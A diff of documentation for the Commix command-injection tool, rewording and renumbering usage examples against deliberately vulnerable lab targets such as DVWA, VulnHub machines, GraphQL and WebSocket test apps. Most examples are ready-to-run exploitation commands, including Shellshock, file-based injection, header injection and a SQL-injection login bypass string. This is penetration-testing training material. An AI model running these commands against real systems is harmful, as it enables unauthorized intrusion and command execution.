@@ -15,6 +15,8 @@ This document presents a curated collection of Commix usage examples targeting v
 - The vulnerable target endpoint or parameter.
 - The exact command used to exploit the vulnerability.
 
+---
+
 #### 1. [Damn Vulnerable Web Application](http://www.dvwa.co.uk/)
 
 **Description:**  
@@ -22,7 +24,7 @@ Command injection vulnerability in `vulnerabilities/exec/`. DVWA offers multiple
 
 Below are examples of exploiting each level:
 
-1. Low Security: Minimal filtering allows straightforward command injection via form input.
+**Low security**: Application applies minimal input checks, making it highly susceptible to straightforward command injection. Commix can exploit such targets easily using default payloads without the need for advanced evasion techniques.
 
 **Usage example:**  
 ```bash
@@ -31,7 +33,7 @@ python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#"
 --cookie="security=low; PHPSESSID=nq30op434117mo7o2oe5bl7is4"
 ```
 
-2. Medium Security: Basic input validation is introduced; Commix adapts to slightly hardened filters.
+**Medium security**: Application introduces basic input validation to block obvious command injection attempts. Commix automatically adapts to these slightly hardened filters by applying encoding, separator manipulation, and evasion techniques to successfully inject and execute commands.
 
 **Usage example:**  
 ```bash  
@@ -40,7 +42,7 @@ python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#"
 --cookie="security=medium; PHPSESSID=nq30op434117mo7o2oe5bl7is4"
 ```
 
-3. High Security: Advanced sanitization; Commix use specific techniques (e.g., file-based injections) and awareness of web root.
+**High security**: Application introduces advanced input validation to block obvious command injection attempts. Commix can bypass advanced input sanitization and output filtering by using file-based injection techniques (`--technique=F`) in combination with a user-specified web root path (`--web-root`). 
 
 **Usage example:**  
 ```bash  
@@ -51,10 +53,12 @@ python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#"
 --web-root="/var/www/html/"
 ```
 
+---
+
 #### 2. [php-Charts 1.0](http://www.exploit-db.com/exploits/25496/)
 
 **Description:**  
-`GET`-based parameter injection with custom prefix/suffix. This example demonstrates injection via a vulnerable `type` parameter using custom payload encapsulation to bypass basic filtering.
+`GET`-based parameter injection with custom `prefix` / `suffix`. This example demonstrates injection via a vulnerable `type` parameter using custom payload encapsulation to bypass basic filtering.
 
 **Usage example:**  
 ```bash  
@@ -62,6 +66,8 @@ python commix.py --url="http://192.168.178.55/php-charts_v1.0/wizard/index.php?t
 --prefix="'" \
 --suffix="//"
 ```
+
+---
 
 #### 3. [OWASP Mutillidae](https://www.owasp.org/index.php/Category:OWASP_Mutillidae)
 
@@ -76,10 +82,12 @@ python commix.py --url="http://192.168.178.46/mutillidae/index.php?popUpNotifica
 --proxy="127.0.0.1:8081"
 ```
 
+---
+
 #### 4. [Persistence](https://www.vulnhub.com/entry/persistence-1,103/)
 
 **Description:**  
-Command injection in `debug.php`, using alternative shell. Commix supports alternative shell types for stable exploitation; here, `Python` is used for environments where bash or sh are not suitable.
+Command injection in `debug.php`, using alternative shell. Commix supports alternative shell types for stable exploitation; here, `Python` is used for environments where `bash` or `sh` are not suitable.
 
 **Usage example:**  
 ```bash  
@@ -87,6 +95,8 @@ python commix.py --url="http://192.168.178.8/debug.php" \
 --data="addr=127.0.0.1" \
 --alter-shell="Python"
 ```
+
+---
 
 #### 5. [Damn Vulnerable NodeJS Application](https://github.com/appsecco/dvna)
 
@@ -99,6 +109,8 @@ python commix.py --url="http://127.0.0.1:9090/app/ping" \
 --data "address=127.0.0.1" \
 --cookie="connect.sid=s%3AIdvte5ieuGQC5C8jt5aSyUTSF8xZtls8.3fwCVsyypx%2BLGXtiF1JTBrqbmjp%2B29vwKoL0uxcHub8"
 ```
+
+---
 
 #### 6. [Kioptrix: Level 1.1 (#2)](http://www.kioptrix.com/dlvm/Kioptrix_Level_2.rar)
 
@@ -113,6 +125,8 @@ python commix.py --url="http://192.168.178.2/pingit.php" \
 --auth-data="uname=admin&psw=%27+OR+1%3D1--+-&btnLogin=Login"
 ```
 
+---
+
 #### 7. [Kioptrix: 2014 (#5)](https://www.vulnhub.com/entry/kioptrix-2014-5,62/)
 
 **Description:**  
@@ -126,24 +140,26 @@ python commix.py --url="http://192.168.178.6:8080/phptax/drawimage.php?pfilez=12
 --web-root="/"
 ```
 
+---
+
 #### 8. [CVE-2014-6271/Shellshock](https://pentesterlab.com/exercises/cve-2014-6271):
 
 **Description:**  
 Shellshock-vulnerable CGI endpoint
 
-Commix can exploit Bash environment variable injection flaws directly with `--shellshock`.
+Commix can directly exploit `Bash` environment variable injection vulnerabilities (commonly known as `Shellshock`) using the `--shellshock` option. This allows detection and exploitation of affected targets by injecting payloads through vulnerable HTTP headers or parameters that influence Bash environment variables.
 
 **Usage example:**  
 ```bash  
 python commix.py --url="http://192.168.178.4/cgi-bin/status/" --shellshock
 ```
 
+---
+
 #### 9. [commix-testbed (cookie)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/cookie/cookie(classic).php)
 
 **Description:**  
-Classic injection via `cookie` parameter
-
-A simple injection through the `addr` cookie using classic OS command injection technique.
+Commix supports exploiting command injection vulnerabilities through `Cookie` parameters. This example focuses on the `addr` cookie value for injection.
 
 **Usage example:**  
 ```bash  
@@ -152,22 +168,26 @@ python commix.py --url="http://127.0.0.1/scenarios/cookie/cookie(classic).php" \
 --cookie="addr=127.0.0.1"
 ```
 
+---
+
 #### 10. Example against [commix-testbed (user-agent)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/user-agent/ua(classic).php)
 
 **Description:**  
-Classic injection through `User-Agent` header. Header-based injection example using `-p user-agent` flag.
+This example demonstrates exploiting a classic injection vulnerability in the `User-Agent` header by specifying the injection point with the `-p user-agent` flag. The `--level=3` option increases the number of tests and payloads to improve detection accuracy.
 
 **Usage example:**  
 ```bash  
-python commix.py --url="http://127.0.0.1/scenarios/user-agent/ua(blind).php" \
+python commix.py --url="http://127.0.0.1/scenarios/user-agent/ua(classic).php" \
 --level=3 \
 -p user-agent
 ```
 
+---
+
 #### 11. [commix-testbed (referer)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/referer/referer(classic).php)
 
 **Description:**  
-Command injection in `Referer` header. Header-based injection example using `-p referer` flag.
+This example demonstrates exploiting a classic injection vulnerability in the `Referer` header by specifying the injection point with the `-p referer` flag. The `--level=3` option increases the number of tests and payloads to improve detection accuracy.
 
 **Usage example:**  
 ```bash  
@@ -176,10 +196,12 @@ python commix.py --url="http://127.0.0.1/scenarios/referer/referer(classic).php"
 -p referer
 ```
 
+---
+
 #### 12. [Flick 2](https://www.vulnhub.com/entry/flick-2,122/)
 
 **Description:**  
-Header-based injection with custom authentication headers and base64 encoding. Useful for APIs or services expecting base64-encoded payloads and token-based auth.
+Commix supports injecting payloads into custom HTTP headers, including authentication headers, with optional `Base64` encoding. This is especially useful when testing APIs or services that require token-based authentication and expect `Base64`-encoded data in headers.
 
 **Usage example:**  
 ```bash  
@@ -188,10 +210,12 @@ python commix.py --url="https://192.168.2.12/do/cmd/*" \
 --base64
 ```
 
+---
+
 #### 13. [commix-testbed (JSON-based)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/classic_json.php):
 
 **Description:**  
-Classic injection in JSON body, `addr` field. Commix detects JSON content automatically and modifies addr for injection.
+Commix automatically detects `JSON` content in the request body and targets specified fields for injection. In this example, the `addr` field within the `JSON` payload is modified to exploit command injection vulnerabilities.
 
 **Usage example:**  
 ```bash  
@@ -199,24 +223,17 @@ python commix.py --url="http://127.0.0.1/scenarios/regular/POST/classic_json.php
 --data='{"addr":"127.0.0.1","name":"ancst"}'
 ```
 
-#### 14. [SickOs 1.1](https://www.vulnhub.com/entry/sickos-11,132/)
+---
+
+#### 14. [Damn Vulnerable GraphQL Application](https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application)
 
 **Description:**  
-Shellshock injection. The remote CGI script is vulnerable to `Shellshock`; traffic is routed through a local proxy.
+Commix supports detecting and exploiting command injection vulnerabilities within `GraphQL` mutations and queries by injecting payloads into parameters embedded in the `GraphQL` request body.
 
-**Usage example:**  
-```bash  
-python commix.py --url="http://192.168.2.8/cgi-bin/status" \
---shellshock \
---proxy="192.168.2.8:3128"
-```
-
-#### 15. [Damn Vulnerable GraphQL Application](https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application)
-
-**Description:**  
-GraphQL mutation and query-based command injection.
+In following both cases, commix parses the `JSON` payload and injects malicious commands into the specified `GraphQL` parameters to test and exploit command injection flaws.
 
 1. `ImportPaste` Mutation Injection:
+Example of exploiting injection via a GraphQL mutation.
 
 **Usage example:**  
 ```bash  
@@ -225,18 +242,21 @@ python commix.py --url="http://127.0.0.1:5000/graphql" \
 ```
 
 2. `systemDiagnostics` Query Injection:
+Example of targeting a vulnerable GraphQL query, injecting into the `cmd` parameter.
 
-**Usage example:**  
+**Usage example:**   
 ```bash  
 python commix.py --url="http://127.0.0.1:5000/graphql" \
 --data='{"query":"query {systemDiagnostics(username:\"admin\" , password:\"admin123\" , cmd:\"test\")}"}' \
 -p cmd
 ```
 
-#### 16. [commix-testbed (XML-based)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/classic_xml.php)
+---
+
+#### 15. [commix-testbed (XML-based)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/classic_xml.php)
 
 **Description:**  
-XML payload in body, `addr` element vulnerable.
+Commix supports injecting payloads into `XML` data sent in the request body. This example targets the `addr` element within the `XML` structure, which is vulnerable to command injection.
 
 **Usage example:**  
 ```bash  
@@ -244,18 +264,23 @@ python commix.py --url="http://127.0.0.1/scenarios/regular/POST/classic_xml.php"
 --data='<?xml version="1.0" encoding="UTF-8"?><ping><addr>127.0.0.1</addr><count>4</count></ping>'
 ```
 
-#### 17. [Damn Vulnerable Web Sockets](https://github.com/interference-security/DVWS)
+---
+
+#### 16. [Damn Vulnerable Web Sockets](https://github.com/interference-security/DVWS)
 
 **Description:**  
-WebSocket-connected backend, triggered via HTTP to WebSocket proxy.
+Commix can exploit command injection vulnerabilities in backends accessible only through `WebSocket` proxies. This method enables testing and exploitation in scenarios where direct HTTP access to the backend is unavailable, but traffic is proxied via `WebSocket` connections. By bridging traditional HTTP injection techniques with WebSocket communication, commix broadens the attack surface for modern web applications.
 
-1. Use [HTTP2WebSocket](https://github.com/dawid-czarnecki/HTTP2WebSocket) to run the listener on port 3333 and connect to dvws.local:8080 web socket app on every HTTP request:
+This setup requires an `HTTP-to-WebSocket` proxy that forwards HTTP requests to the `WebSocket` application, facilitating seamless injection testing over `WebSocket` protocols.
+
+1. Run the [HTTP2WebSocket](https://github.com/dawid-czarnecki/HTTP2WebSocket) listener on port `3333` to proxy requests to the `WebSocket` app at `ws://dvws.local:8080`:
 
 **Usage example:**  
 ```bash  
 python HTTP2WebSocket.py -l 3333 -t ws://dvws.local:8080
 ```
-2. Exploit the OS command execution:
+
+2. Once the HTTP-to-WebSocket proxy is established and listening on the specified port, Commix sends its injection payloads to the proxied HTTP endpoint. By modifying parameters such as addr in the POST data, commix leverages the proxy to interact with the WebSocket-connected backend, triggering command injection vulnerabilities.
 
 **Usage example:**  
 ```bash  
